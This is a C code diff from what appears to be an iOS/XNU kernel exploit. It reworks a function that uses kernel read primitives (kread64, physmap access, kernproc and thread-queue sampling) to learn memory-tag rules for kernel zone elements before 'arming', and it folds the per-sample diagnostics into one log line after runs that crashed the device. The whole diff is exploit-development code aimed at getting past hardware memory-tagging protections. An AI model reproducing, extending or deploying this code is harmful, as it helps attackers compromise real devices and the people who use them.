@@ -4803,39 +4803,36 @@ static uint64_t rc_tro_tagged_from_raw(uint64_t v) {
 // tagged-form entries are NEVER dereferenced raw (device panic
 // 2026-12-29 082305: stored-form thread entry attempted tag d vs
 // granule 8 in the arm-candidate enumeration).
+//
+// Diagnostics go out as ONE long line: the app logger dropped the
+// per-sample print bursts on both 2026-12-29 runs (panics), while
+// the final decision line survived each time.
 static uint32_t rc_learn_tro_tag(uint64_t canonTro)
 {
     static int tried = 0;
     if (tried) return krw_tro_tag_learned;
     tried = 1;
-    printf("[RC] tro tag learn: enter canonTro=%#llx\n",
-           (unsigned long long)canonTro);
-    fflush(stdout);
     krw_zone_probe();   // one-shot: captures tro/proc/thread zone params
     krw_tag_probe(0);   // one-shot: SPTM slots
-    if (!canonTro) return 0;
-    if (!krw_tro_zone_elemsize || !krw_tro_zone_epp ||
-        !krw_proc_zone_elemsize || !krw_proc_zone_epp ||
-        !krw_thread_zone_elemsize || !krw_thread_zone_epp) {
-        printf("[RC] tro tag learn: zone params incomplete tro=%u/%u proc=%u/%u thread=%u/%u; fail-closed\n",
-               krw_tro_zone_elemsize, krw_tro_zone_epp,
-               krw_proc_zone_elemsize, krw_proc_zone_epp,
-               krw_thread_zone_elemsize, krw_thread_zone_epp);
-        fflush(stdout);
-        return 0;
-    }
-    if (!krw_physmap_ensure()) {
-        printf("[RC] tro tag learn: physmap base unavailable; fail-closed\n");
-        fflush(stdout);
-        return 0;
-    }
+
+    char mega[1600];
+    int mo = snprintf(mega, sizeof(mega), "[RC] trotag canonTro=%#llx",
+                      (unsigned long long)canonTro);
+    uint8_t probeTag = 0;
+    bool irgOk = krw_irg_compute(0x12345000ULL, 0xaaabULL, &probeTag);
+    bool physOk = krw_physmap_ensure();
+    mo += snprintf(mega + mo, sizeof(mega) - mo,
+                   " irg=%s%u physbase=%#llx zones tro=%u/%u/%u proc=%u/%u/%u thr=%u/%u/%u",
+                   irgOk ? "ok" : "FAIL", probeTag,
+                   (unsigned long long)krw_physmap_base(),
+                   krw_tro_zone_elemsize, krw_tro_zone_hdr, krw_tro_zone_epp,
+                   krw_proc_zone_elemsize, krw_proc_zone_hdr, krw_proc_zone_epp,
+                   krw_thread_zone_elemsize, krw_thread_zone_hdr,
+                   krw_thread_zone_epp);
     uint64_t troPA = 0;
-    if (!rc_pa_for_canon(canonTro, &troPA)) {
-        printf("[RC] tro tag learn: va_to_pa failed for %#llx; fail-closed\n",
-               (unsigned long long)canonTro);
-        fflush(stdout);
-        return 0;
-    }
+    bool havePA = canonTro && physOk && rc_pa_for_canon(canonTro, &troPA);
+    mo += snprintf(mega + mo, sizeof(mega) - mo, " troPA=%#llx havePA=%d",
+                   (unsigned long long)troPA, (int)havePA);
 
     struct IrgSample {
         const char *label; uint64_t raw; uint64_t elemCanon; uint64_t pa;
@@ -4846,14 +4843,14 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     uint64_t kg = terminus_backend_kernproc_global();
     uint64_t raw0 = kg ? kread64(kg) : 0;
     uint64_t kernCanon = kg ? kread_ptr(kg) : 0;
-    samples[0].label = "kernproc-global";
+    samples[0].label = "kp-global";
     samples[0].raw = raw0;
     samples[0].elemCanon = raw0 ? rc_canonical_from_raw44(raw0) : 0;
     samples[0].elem = krw_proc_zone_elemsize;
     samples[0].hdr = krw_proc_zone_hdr;
     samples[0].epp = krw_proc_zone_epp;
     uint64_t raw1 = kernCanon ? kread64(kernCanon + off_proc_p_list_le_prev) : 0;
-    samples[1].label = "kernproc-le_prev";
+    samples[1].label = "kp-leprev";
     samples[1].raw = raw1;
     samples[1].elemCanon = raw1 ? rc_canonical_from_raw44(raw1) : 0;
     samples[1].elem = krw_proc_zone_elemsize;
@@ -4861,7 +4858,7 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     samples[1].epp = krw_proc_zone_epp;
     uint64_t selfTask = task_self();
     uint64_t raw2 = selfTask ? kread64(selfTask + off_task_threads_next) : 0;
-    samples[2].label = "self-thread-queue";
+    samples[2].label = "thr-queue";
     samples[2].raw = raw2;
     uint64_t e2canon = raw2 ? rc_canonical_from_raw44(raw2) : 0;
     uint64_t e2elem = e2canon;
@@ -4890,24 +4887,14 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                      sp->elemCanon != 0);
         if (sp->plain && rc_pa_for_canon(sp->elemCanon, &sp->pa)) nPlain++;
         else sp->plain = 0;
-        printf("[RC] tro tag learn: sample[%d] %s raw=%#llx want=%u plain=%d elemCanon=%#llx pa=%#llx\n",
-               i, sp->label, (unsigned long long)sp->raw, sp->want, sp->plain,
-               (unsigned long long)sp->elemCanon, (unsigned long long)sp->pa);
-        fflush(stdout);
+        mo += snprintf(mega + mo, sizeof(mega) - mo,
+                       " | %s raw=%#llx want=%u plain=%d pa=%#llx",
+                       sp->label, (unsigned long long)sp->raw, sp->want,
+                       sp->plain, (unsigned long long)sp->pa);
     }
-    printf("[RC] tro tag learn: canonTro=%#llx troPA=%#llx physbase=%#llx plainSamples=%d\n",
-           (unsigned long long)canonTro, (unsigned long long)troPA,
-           (unsigned long long)krw_physmap_base(), nPlain);
-    fflush(stdout);
-    if (!nPlain) {
-        printf("[RC] tro tag learn: NO plain stored-pointer sample (canonical/PAC'd forms only?); NOT arming (fail-closed)\n");
-        fflush(stdout);
-        return 0;
-    }
-    int bestForm = -1, bestRule = -1, nMatch = 0;
-    for (int form = 0; form < 2; form++) {
-        for (int rule = 0; rule < 3; rule++) {
-            int m = 0;
+    int matchCnt[2][3] = {{0}};
+    for (int form = 0; form < 2; form++)
+        for (int rule = 0; rule < 3; rule++)
             for (int i = 0; i < 3; i++) {
                 if (!samples[i].plain) continue;
                 uint8_t t = 0xff;
@@ -4915,17 +4902,26 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                                   samples[i].elem, samples[i].hdr,
                                   samples[i].epp, &t) &&
                     t == samples[i].want)
-                    m++;
+                    matchCnt[form][rule]++;
             }
-            printf("[RC] tro tag learn: form=%d (%s) rule=%d matches %d/%d plain samples\n",
-                   form, form == 0 ? "physVA" : "wideVA", rule, m, nPlain);
-            fflush(stdout);
-            if (m == nPlain) { nMatch++; bestForm = form; bestRule = rule; }
-        }
-    }
-    if (nMatch != 1) {
-        printf("[RC] tro tag learn: %d unanimous (form,rule) combos; NOT arming (fail-closed)\n",
-               nMatch);
+    mo += snprintf(mega + mo, sizeof(mega) - mo,
+                   " | plain=%d combos phys[%d %d %d] wide[%d %d %d]",
+                   nPlain,
+                   matchCnt[0][0], matchCnt[0][1], matchCnt[0][2],
+                   matchCnt[1][0], matchCnt[1][1], matchCnt[1][2]);
+    int bestForm = -1, bestRule = -1, nMatch = 0;
+    for (int form = 0; form < 2; form++)
+        for (int rule = 0; rule < 3; rule++)
+            if (nPlain > 0 && matchCnt[form][rule] == nPlain) {
+                nMatch++; bestForm = form; bestRule = rule;
+            }
+    mo += snprintf(mega + mo, sizeof(mega) - mo, " unanimous=%d", nMatch);
+    printf("%s\n", mega);
+    fflush(stdout);
+
+    if (!havePA || nMatch != 1) {
+        printf("[RC] tro tag learn: NOT arming (havePA=%d unanimous=%d); fail-closed\n",
+               (int)havePA, nMatch);
         fflush(stdout);
         return 0;
     }
